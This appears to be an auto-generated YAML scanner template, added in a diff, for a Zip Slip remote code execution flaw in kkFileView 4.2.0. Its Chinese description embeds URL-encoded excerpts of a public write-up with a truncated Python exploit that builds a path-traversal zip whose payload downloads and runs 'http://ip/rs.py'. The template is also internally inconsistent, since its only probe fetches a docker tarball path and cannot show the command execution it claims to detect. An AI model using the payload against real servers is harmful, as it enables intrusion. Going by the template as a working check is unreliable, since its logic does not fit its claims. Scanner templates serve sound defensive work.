@@ -1,0 +1,125 @@
+Id:
+VulnIde: 'vuln-Tss-5071'
+Name: 'kkFileView任意文件上传致远程代码执行漏洞(QVD-2024-14703)'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/resource/kkFileView-4.2.0-docker.tar'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】kkFileView任意文件上传致远程代码执行漏洞(QVD-2024-14703)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EkkFileView 任意文件上传致远程代码执行漏洞(QVD-2024-14703)%3C/h1%3E
+  %3Ch3%3E漏洞描述%3C/h3%3E
+  %3Cp%3E在v4.2.0版本的更新中，由于前台上传功能在处理压缩包时，从仅获取文件名改为获取文件名及其目录，导致出现了Zip Slip漏洞。这使得攻击者可上传包含恶意代码的压缩包并覆盖系统文件，随后通过调用这些被覆盖的文件实现远程代码执行。%3C/p%3E
+  %3Ch3%3E漏洞复现%3C/h3%3E
+  %3Cp%3E1、下载镜像%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ewget https://kkview.cn/resource/kkFileView-4.2.0-docker.tar
+  %3C/pre%3E
+  %3Cp%3E2、导入启动%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker load -i kkFileView-4.2.0-docker.tar
+  docker run -d -it -p 8012:8012 keking/kkfileview:4.2.0
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718526428739031.png" alt="image"%3E%3Cbr%3E
+  3、访问如下%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240616/1718526428279687.png" alt="image"%3E%3Cbr%3E
+  3、生存恶意压缩包脚本%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eimport zipfile
+  if __name__ == "__main__":
+   try:
+   binary1 = b'test'
+   binary2 = b'import os\r\nos.system(\'wget http://ip/rs.py && python3 rs.py\')'
+   zipFile = zipfile.ZipFile("rce.zip", "a", zipfile.ZIP_DEFLATED)
+   info = zipfile.ZipInfo("rce.zip")
+   zipFile.writestr("rce", binary1)
+   zipFile.writestr("../../../../../../../../../../../../../../../../../../../opt/libreoffice7.3/program/uno.p
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6799）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106799
+  http://ip/rs.py
+  https://www.yuque.com/lemonlove7/wiki/xf2gefkg0xo5ayz6
+  https://www.yuque.com/lemonlove7/wiki/xf2gefkg0xo5ayz6%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: kkFileView任意文件上传致远程代码执行漏洞(QVD-2024-14703)
+    Description: |
+      【语料描述】kkFileView任意文件上传致远程代码执行漏洞(QVD-2024-14703)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EkkFileView 任意文件上传致远程代码执行漏洞(QVD-2024-14703)%3C/h1%3E
+      %3Ch3%3E漏洞描述%3C/h3%3E
+      %3Cp%3E在v4.2.0版本的更新中，由于前台上传功能在处理压缩包时，从仅获取文件名改为获取文件名及其目录，导致出现了Zip Slip漏洞。这使得攻击者可上传包含恶意代码的压缩包并覆盖系统文件，随后通过调用这些被覆盖的文件实现远程代码执行。%3C/p%3E
+      %3Ch3%3E漏洞复现%3C/h3%3E
+      %3Cp%3E1、下载镜像%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ewget https://kkview.cn/resource/kkFileView-4.2.0-docker.tar
+      %3C/pre%3E
+      %3Cp%3E2、导入启动%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker load -i kkFileView-4.2.0-docker.tar
+      docker run -d -it -p 8012:8012 keking/kkfileview:4.2.0
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718526428739031.png" alt="image"%3E%3Cbr%3E
+      3、访问如下%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240616/1718526428279687.png" alt="image"%3E%3Cbr%3E
+      3、生存恶意压缩包脚本%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eimport zipfile
+      if __name__ == "__main__":
+       try:
+       binary1 = b'test'
+       binary2 = b'import os\r\nos.system(\'wget http://ip/rs.py && python3 rs.py\')'
+       zipFile = zipfile.ZipFile("rce.zip", "a", zipfile.ZIP_DEFLATED)
+       info = zipfile.ZipInfo("rce.zip")
+       zipFile.writestr("rce", binary1)
+       zipFile.writestr("../../../../../../../../../../../../../../../../../../../opt/libreoffice7.3/program/uno.p
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6799）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6799)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6799). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
